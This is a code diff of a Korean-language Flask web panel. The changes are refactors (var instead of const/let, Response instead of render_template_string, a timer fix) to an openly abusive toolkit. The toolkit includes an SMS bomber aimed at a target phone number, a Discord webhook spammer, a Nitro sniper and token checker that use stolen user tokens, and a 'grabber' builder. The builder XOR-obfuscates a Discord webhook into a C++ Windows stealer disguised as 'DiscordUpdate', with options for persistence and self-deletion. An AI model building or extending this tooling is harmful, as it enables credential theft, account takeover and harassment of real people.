@@ -1,4 +1,4 @@
-from flask import Flask, request, jsonify, render_template_string
+from flask import Flask, request, jsonify, Response
 import asyncio
 import aiohttp
 import hashlib
@@ -331,8 +331,8 @@ button:disabled{opacity:.35;cursor:not-allowed}
 
 namespace fs = std::filesystem;
 
-static const unsigned char kEnc[] = { {{WEBHOOK_BYTES}} };
-static const unsigned char kKey = {{KEY}};
+static const unsigned char kEnc[] = { __WEBHOOK_BYTES__ };
+static const unsigned char kKey = __KEY__;
 
 std::wstring GetAppData() {
     PWSTR p = nullptr;
@@ -469,14 +469,14 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 </div>
 
 <script>
-let pendingScope = null;
-let pendingCallback = null;
-let smsPoll = null, whPoll = null, nitroPoll = null, tokPoll = null;
+var pendingScope = null;
+var pendingCallback = null;
+var smsPoll = null, whPoll = null, nitroPoll = null, tokPoll = null;
 
 function openPw(scope, cb) {
   pendingScope = scope;
   pendingCallback = cb;
-  const titles = { admin: '관리자 비밀번호', token: '토큰 비밀번호', text: '문자 비밀번호' };
+  var titles = { admin: '관리자 비밀번호', token: '토큰 비밀번호', text: '문자 비밀번호' };
   document.getElementById('pwtitle').textContent = titles[scope] || '비밀번호';
   document.getElementById('pwinput').value = '';
   document.getElementById('pwerr').textContent = '';
@@ -488,46 +488,50 @@ function closePw() {
   document.getElementById('pwmodal').classList.add('hidden');
 }
 async function submitPw() {
-  const pw = document.getElementById('pwinput').value;
-  const res = await fetch('/api/auth/login', {
-    method:'POST', headers:{'Content-Type':'application/json'},
-    body: JSON.stringify({password: pw, scope: pendingScope})
+  var pw = document.getElementById('pwinput').value;
+  var res = await fetch('/api/auth/login', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ password: pw, scope: pendingScope })
   });
-  if (!res.ok) { document.getElementById('pwerr').textContent = '비밀번호가 틀렸어'; return; }
-  const j = await res.json();
+  if (!res.ok) {
+    document.getElementById('pwerr').textContent = '비밀번호가 틀렸어';
+    return;
+  }
+  var j = await res.json();
   localStorage.setItem(pendingScope + 'Auth', j.session);
-  const cb = pendingCallback;
+  var cb = pendingCallback;
   document.getElementById('pwmodal').classList.add('hidden');
   if (cb) cb();
 }
 
 function applyTab(id, ev) {
   if (ev) {
-    document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+    document.querySelectorAll('.tab').forEach(function(t) { t.classList.remove('active'); });
     ev.target.classList.add('active');
   }
-  document.querySelectorAll('.main').forEach(m => m.classList.add('hidden'));
+  document.querySelectorAll('.main').forEach(function(m) { m.classList.add('hidden'); });
   document.getElementById('tab-' + id).classList.remove('hidden');
   if (id === 'admin') loadAdmin();
 }
 
 function switchTab(id, ev) {
-  if (id === 'sms' && !localStorage.getItem('textAuth')) { openPw('text', () => applyTab('sms', ev)); return; }
-  if ((id === 'token' || id === 'grabber') && !localStorage.getItem('tokenAuth')) { openPw('token', () => applyTab(id, ev)); return; }
-  if (id === 'admin' && !localStorage.getItem('adminAuth')) { openPw('admin', () => applyTab('admin', ev)); return; }
+  if (id === 'sms' && !localStorage.getItem('textAuth')) { openPw('text', function(){ applyTab('sms', ev); }); return; }
+  if ((id === 'token' || id === 'grabber') && !localStorage.getItem('tokenAuth')) { openPw('token', function(){ applyTab(id, ev); }); return; }
+  if (id === 'admin' && !localStorage.getItem('adminAuth')) { openPw('admin', function(){ applyTab('admin', ev); }); return; }
   applyTab(id, ev);
 }
 
 function authHeader(scope) {
-  const k = localStorage.getItem(scope + 'Auth');
-  return k ? {'X-Auth': k} : {};
+  var k = localStorage.getItem(scope + 'Auth');
+  return k ? { 'X-Auth': k } : {};
 }
 
 function appendLog(box, msg) {
-  const el = document.getElementById('log-' + box);
-  const line = document.createElement('div');
-  if (msg.startsWith('[+]')) line.className = 'ok';
-  else if (msg.startsWith('[-]')) line.className = 'err';
+  var el = document.getElementById('log-' + box);
+  var line = document.createElement('div');
+  if (msg.indexOf('[+]') === 0) line.className = 'ok';
+  else if (msg.indexOf('[-]') === 0) line.className = 'err';
   else line.className = 'info';
   line.textContent = msg;
   el.appendChild(line);
@@ -537,12 +541,12 @@ function clearLog(box) { document.getElementById('log-' + box).innerHTML = ''; }
 
 function fmtSec(s) {
   s = Math.max(0, Math.floor(s));
-  const h = Math.floor(s / 3600), m = Math.floor((s % 3600) / 60), sec = s % 60;
+  var h = Math.floor(s / 3600), m = Math.floor((s % 3600) / 60), sec = s % 60;
   return h + '시간 ' + m + '분 ' + sec + '초';
 }
 
 async function startSMS() {
-  const data = {
+  var data = {
     phone: document.getElementById('sms_target').value,
     proxies: document.getElementById('sms_proxies').value,
     skip: document.getElementById('sms_skip').value,
@@ -551,12 +555,12 @@ async function startSMS() {
     hours: document.getElementById('sms_hours').value
   };
   document.getElementById('log-sms').innerHTML = '';
-  const res = await fetch('/api/sms/start', {
-    method:'POST',
-    headers: Object.assign({'Content-Type':'application/json'}, authHeader('text')),
+  var res = await fetch('/api/sms/start', {
+    method: 'POST',
+    headers: Object.assign({ 'Content-Type': 'application/json' }, authHeader('text')),
     body: JSON.stringify(data)
   });
-  if (res.status === 401) { localStorage.removeItem('textAuth'); openPw('text', () => applyTab('sms')); return; }
+  if (res.status === 401) { localStorage.removeItem('textAuth'); openPw('text', function(){ applyTab('sms'); }); return; }
   if (res.ok) {
     document.getElementById('btn-sms-start').disabled = true;
     document.getElementById('btn-sms-stop').disabled = false;
@@ -564,20 +568,20 @@ async function startSMS() {
     if (smsPoll) clearInterval(smsPoll);
     smsPoll = setInterval(pollSMS, 1500);
   } else {
-    const j = await res.json().catch(()=>({error:'?'}));
+    var j = await res.json().catch(function(){ return { error: '?' }; });
     appendLog('sms', '[-] ' + j.error);
   }
 }
 async function pollSMS() {
   try {
-    const res = await fetch('/api/sms/status');
-    const d = await res.json();
+    var res = await fetch('/api/sms/status');
+    var d = await res.json();
     document.getElementById('sms_sent').textContent = d.sent;
     document.getElementById('sms_fail').textContent = d.fail;
     document.getElementById('sms_total').textContent = d.sent + d.fail;
     document.getElementById('sms_remaining').textContent =
       (d.remaining === null || d.remaining === undefined) ? '무제한' : fmtSec(d.remaining);
-    (d.logs || []).forEach(m => appendLog('sms', m));
+    (d.logs || []).forEach(function(m){ appendLog('sms', m); });
     if (!d.running) {
       document.getElementById('btn-sms-start').disabled = false;
       document.getElementById('btn-sms-stop').disabled = true;
@@ -586,10 +590,10 @@ async function pollSMS() {
     }
   } catch(e) {}
 }
-async function stopSMS() { await fetch('/api/sms/stop', {method:'POST'}); appendLog('sms', '[*] 중지'); }
+async function stopSMS() { await fetch('/api/sms/stop', { method: 'POST' }); appendLog('sms', '[*] 중지'); }
 
 async function startWH() {
-  const data = {
+  var data = {
     urls: document.getElementById('wh_urls').value,
     msgs: document.getElementById('wh_msgs').value,
     count: document.getElementById('wh_count').value,
@@ -597,21 +601,25 @@ async function startWH() {
     embed: document.getElementById('wh_embed').checked
   };
   document.getElementById('log-wh').innerHTML = '';
-  const res = await fetch('/api/webhook/start', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(data)});
+  var res = await fetch('/api/webhook/start', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(data) });
   if (res.ok) {
     document.getElementById('btn-wh-start').disabled = true;
     document.getElementById('btn-wh-stop').disabled = false;
     if (whPoll) clearInterval(whPoll);
     whPoll = setInterval(pollWH, 1500);
-  } else { const j = await res.json().catch(()=>({error:'?'})); appendLog('wh', '[-] ' + j.error); }
+  } else {
+    var j = await res.json().catch(function(){ return { error: '?' }; });
+    appendLog('wh', '[-] ' + j.error);
+  }
 }
 async function pollWH() {
   try {
-    const res = await fetch('/api/webhook/status'); const d = await res.json();
+    var res = await fetch('/api/webhook/status');
+    var d = await res.json();
     document.getElementById('wh_sent').textContent = d.sent;
     document.getElementById('wh_fail').textContent = d.fail;
     document.getElementById('wh_total').textContent = d.sent + d.fail;
-    (d.logs || []).forEach(m => appendLog('wh', m));
+    (d.logs || []).forEach(function(m){ appendLog('wh', m); });
     if (!d.running) {
       document.getElementById('btn-wh-start').disabled = false;
       document.getElementById('btn-wh-stop').disabled = true;
@@ -619,27 +627,31 @@ async function pollWH() {
     }
   } catch(e) {}
 }
-async function stopWH() { await fetch('/api/webhook/stop', {method:'POST'}); appendLog('wh', '[*] 중지'); }
+async function stopWH() { await fetch('/api/webhook/stop', { method: 'POST' }); appendLog('wh', '[*] 중지'); }
 
 async function startNitro() {
-  const data = {
+  var data = {
     tokens: document.getElementById('nitro_tokens').value,
     channels: document.getElementById('nitro_channels').value,
     keyword: document.getElementById('nitro_keyword').value
   };
   document.getElementById('log-nitro').innerHTML = '';
-  const res = await fetch('/api/nitro/start', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(data)});
+  var res = await fetch('/api/nitro/start', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(data) });
   if (res.ok) {
     document.getElementById('btn-nitro-start').disabled = true;
     document.getElementById('btn-nitro-stop').disabled = false;
     if (nitroPoll) clearInterval(nitroPoll);
     nitroPoll = setInterval(pollNitro, 2000);
-  } else { const j = await res.json().catch(()=>({error:'?'})); appendLog('nitro', '[-] ' + j.error); }
+  } else {
+    var j = await res.json().catch(function(){ return { error: '?' }; });
+    appendLog('nitro', '[-] ' + j.error);
+  }
 }
 async function pollNitro() {
   try {
-    const res = await fetch('/api/nitro/status'); const d = await res.json();
-    (d.logs || []).forEach(m => appendLog('nitro', m));
+    var res = await fetch('/api/nitro/status');
+    var d = await res.json();
+    (d.logs || []).forEach(function(m){ appendLog('nitro', m); });
     if (!d.running) {
       document.getElementById('btn-nitro-start').disabled = false;
       document.getElementById('btn-nitro-stop').disabled = true;
@@ -647,33 +659,37 @@ async function pollNitro() {
     }
   } catch(e) {}
 }
-async function stopNitro() { await fetch('/api/nitro/stop', {method:'POST'}); appendLog('nitro', '[*] 중지'); }
+async function stopNitro() { await fetch('/api/nitro/stop', { method: 'POST' }); appendLog('nitro', '[*] 중지'); }
 
 async function startTok() {
-  const data = {
+  var data = {
     tokens: document.getElementById('tok_list').value,
     billing: document.getElementById('tok_billing').checked
   };
   document.getElementById('log-tok').innerHTML = '';
-  const res = await fetch('/api/token/start', {
-    method:'POST',
-    headers: Object.assign({'Content-Type':'application/json'}, authHeader('token')),
+  var res = await fetch('/api/token/start', {
+    method: 'POST',
+    headers: Object.assign({ 'Content-Type': 'application/json' }, authHeader('token')),
     body: JSON.stringify(data)
   });
-  if (res.status === 401) { localStorage.removeItem('tokenAuth'); openPw('token', () => applyTab('token')); return; }
+  if (res.status === 401) { localStorage.removeItem('tokenAuth'); openPw('token', function(){ applyTab('token'); }); return; }
   if (res.ok) {
     document.getElementById('btn-tok-start').disabled = true;
     if (tokPoll) clearInterval(tokPoll);
     tokPoll = setInterval(pollTok, 1000);
-  } else { const j = await res.json().catch(()=>({error:'?'})); appendLog('tok', '[-] ' + j.error); }
+  } else {
+    var j = await res.json().catch(function(){ return { error: '?' }; });
+    appendLog('tok', '[-] ' + j.error);
+  }
 }
 async function pollTok() {
   try {
-    const res = await fetch('/api/token/status'); const d = await res.json();
+    var res = await fetch('/api/token/status');
+    var d = await res.json();
     document.getElementById('tok_valid').textContent = d.valid;
     document.getElementById('tok_invalid').textContent = d.invalid;
     document.getElementById('tok_total').textContent = d.valid + d.invalid;
-    (d.logs || []).forEach(m => appendLog('tok', m));
+    (d.logs || []).forEach(function(m){ appendLog('tok', m); });
     if (!d.running) {
       document.getElementById('btn-tok-start').disabled = false;
       clearInterval(tokPoll);
@@ -682,29 +698,29 @@ async function pollTok() {
 }
 
 function buildGrabber() {
-  const wh = document.getElementById('gb_wh').value.trim();
-  const name = (document.getElementById('gb_name').value.trim() || 'DiscordUpdate').replace(/\.exe$/i, '');
-  const persist = document.getElementById('gb_persist').checked;
-  const selfdel = document.getElementById('gb_selfdel').checked;
-  const st = document.getElementById('gb_status');
-  if (!wh.startsWith('https://discord.com/api/webhooks/')) {
+  var wh = document.getElementById('gb_wh').value.trim();
+  var name = (document.getElementById('gb_name').value.trim() || 'DiscordUpdate').replace(/\\.exe$/i, '');
+  var persist = document.getElementById('gb_persist').checked;
+  var selfdel = document.getElementById('gb_selfdel').checked;
+  var st = document.getElementById('gb_status');
+  if (wh.indexOf('https://discord.com/api/webhooks/') !== 0) {
     st.style.color = '#ff1f3d';
     st.textContent = '[-] 주소 형식이 잘못됐어';
     return;
   }
-  const key = 1 + Math.floor(Math.random() * 255);
-  const enc = new TextEncoder().encode(wh);
-  const bytes = [];
-  for (const b of enc) bytes.push('0x' + (b ^ key).toString(16).padStart(2, '0').toUpperCase());
-  let src = document.getElementById('gb_tpl').value;
-  src = src.replace('{{WEBHOOK_BYTES}}', bytes.join(', '));
-  src = src.replace('{{KEY}}', '0x' + key.toString(16).padStart(2, '0').toUpperCase());
-  let defines = '';
-  if (persist) defines += '#define PERSIST 1\n';
-  if (selfdel) defines += '#define SELFDELETE 1\n';
+  var key = 1 + Math.floor(Math.random() * 255);
+  var enc = new TextEncoder().encode(wh);
+  var bytes = [];
+  for (var i = 0; i < enc.length; i++) bytes.push('0x' + (enc[i] ^ key).toString(16).padStart(2, '0').toUpperCase());
+  var src = document.getElementById('gb_tpl').value;
+  src = src.split('__WEBHOOK_BYTES__').join(bytes.join(', '));
+  src = src.split('__KEY__').join('0x' + key.toString(16).padStart(2, '0').toUpperCase());
+  var defines = '';
+  if (persist) defines += '#define PERSIST 1\\n';
+  if (selfdel) defines += '#define SELFDELETE 1\\n';
   src = defines + src;
-  const blob = new Blob([src], {type:'text/plain'});
-  const a = document.createElement('a');
+  var blob = new Blob([src], { type: 'text/plain' });
+  var a = document.createElement('a');
   a.href = URL.createObjectURL(blob);
   a.download = 'grabber.cpp';
   document.body.appendChild(a);
@@ -716,15 +732,15 @@ function buildGrabber() {
 }
 
 async function loadAdmin() {
-  const key = localStorage.getItem('adminAuth');
+  var key = localStorage.getItem('adminAuth');
   if (!key) return;
-  const res = await fetch('/api/admin/passwords', {headers: {'X-Auth': key}});
+  var res = await fetch('/api/admin/passwords', { headers: { 'X-Auth': key } });
   if (!res.ok) {
     localStorage.removeItem('adminAuth');
-    openPw('admin', () => applyTab('admin'));
+    openPw('admin', function(){ applyTab('admin'); });
     return;
   }
-  const j = await res.json();
+  var j = await res.json();
   document.getElementById('adm_token').textContent = j.token;
   document.getElementById('adm_text').textContent = j.text;
   document.getElementById('adm_rotate').textContent = fmtSec(j.next_rotate_in);
@@ -734,7 +750,7 @@ function logoutAdmin() {
   document.getElementById('adm_token').textContent = '-';
   document.getElementById('adm_text').textContent = '-';
   document.getElementById('adm_rotate').textContent = '-';
-  openPw('admin', () => applyTab('admin'));
+  openPw('admin', function(){ applyTab('admin'); });
 }
 </script>
 </body>
@@ -1100,7 +1116,7 @@ async def _tok_worker(tokens, billing):
 
 @app.route("/")
 def index():
-    return render_template_string(HTML)
+    return Response(HTML, content_type="text/html; charset=utf-8")
 
 
 @app.route("/api/health")
@@ -1192,11 +1208,10 @@ def sms_status():
         running = STATE["sms_running"]
         sent, fail = STATE["sent"], STATE["fail"]
         started = STATE.get("sms_started_at")
-    remaining = None
-    if running and started:
         mx = STATE.get("sms_max_seconds", 0)
-        if mx > 0:
-            remaining = max(0, int(mx - (time.monotonic() - started)))
+    remaining = None
+    if running and started and mx > 0:
+        remaining = max(0, int(mx - (time.monotonic() - started)))
     return jsonify({"running": running, "sent": sent, "fail": fail, "logs": new, "remaining": remaining})
 
 
